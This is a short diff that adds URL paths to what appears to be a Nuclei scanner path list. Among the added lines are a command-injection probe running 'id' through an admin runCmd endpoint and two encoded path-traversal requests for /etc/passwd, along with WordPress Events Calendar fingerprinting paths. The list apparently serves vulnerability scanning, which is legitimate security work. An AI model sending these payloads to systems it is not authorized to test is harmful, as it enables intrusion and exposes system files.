@@ -131,3 +131,8 @@
 /socket.io/?EIO=4&transport=polling&sid={{sid}}&t=nuclei2
 /socket.io/?EIO=4&transport=polling&sid={{sid}}&t=nuclei3
 /socket.io/?EIO=4&transport=polling&sid={{sid}}&t=nuclei4
+/AdminPage/conf/runCmd?cmd=id
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/wp-content/plugins/the-events-calendar/readme.txt
+/wp-json/tribe/events/v1/events?per_page=1&status=publish
